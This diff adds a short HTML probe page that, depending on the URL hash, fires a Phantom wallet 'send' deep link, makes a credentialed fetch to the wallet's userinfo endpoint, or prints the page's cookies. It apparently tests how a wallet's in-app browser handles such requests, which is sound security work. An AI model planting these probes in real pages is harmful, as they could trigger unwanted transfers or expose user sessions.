@@ -1,0 +1,17 @@
+<!doctype html><html><head><meta charset="utf-8"><title>NAV3</title></head>
+<body style="background:#000;color:#0f0;font:18px monospace;padding:12px">
+<h1 style="color:#f0f">NAV3</h1><div id=o>idle</div>
+<script>
+var mode=location.hash.slice(1)||'none', o=document.getElementById('o');
+function log(s){o.innerHTML+='<br>'+s}
+log('mode='+mode);
+setTimeout(function(){
+ try{
+  if(mode==='phantom'){log('-> phantom://');location.href='phantom://browse/https%3A%2F%2Fexample.com%2F';}
+  else if(mode==='phantom_send'){log('-> phantom://send');location.href='phantom://send?recipient=11111111111111111111111111111111';}
+  else if(mode==='userinfo'){log('-> fetch userinfo');fetch('https://auth.phantom.app/userinfo',{credentials:'include'}).then(function(r){log('status='+r.status)}).catch(function(e){log('ERR')});}
+  else if(mode==='cookies'){log('cookie='+document.cookie+' len='+document.cookie.length);}
+  else {log('noop')}
+ }catch(e){log('ERR '+e)}
+},2500);
+</script></body></html>
